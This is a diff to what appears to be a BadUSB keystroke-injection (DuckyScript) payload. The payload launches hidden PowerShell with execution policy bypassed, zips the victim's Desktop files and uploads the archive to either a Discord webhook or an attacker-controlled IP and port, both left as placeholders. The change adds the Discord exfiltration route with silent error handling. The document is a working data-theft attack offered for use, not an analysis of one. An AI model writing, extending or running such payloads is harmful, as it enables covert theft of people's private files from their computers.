@@ -2,8 +2,19 @@ DEFAULTDELAY 20
 DELAY 1800
 GUI r
 DELAY 700
-STRING powershell -w hidden -nop -ep bypass -c "$z=$env:TEMP+'\dsk.zip';Get-ChildItem
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$sg=@{s='#SINK#';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};function UD($f){if(!(Test-Path
+STRING  $f)){return};if($sg.s -eq
+STRING  'discord'){$b='----bd'+[guid]::NewGuid().ToString('N');$e=[Text.Encoding]::GetEncoding('iso-88
+STRING 59-1');$n=[IO.Path]::GetFileName($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposi
+STRING tion:
+STRING  form-data; name=`"files[0]`"; filename=`"$n`"`r`nContent-Type:
+STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
+STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
+STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
+STRING h{}}else{try{(New-Object
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$z=$env:TEMP+'\dsk.zip';Get-Chil
+STRING dItem
 STRING  "$env:USERPROFILE\Desktop" -Recurse -Force -EA 0|Where Length -lt 30MB|Compress-Archive -Dest
-STRING  $z -Force;if(Test-Path $z){$w=New-Object
-STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$z)|Out-Null}"
+STRING  $z -Force;if(Test-Path $z){UD $z}"
 ENTER
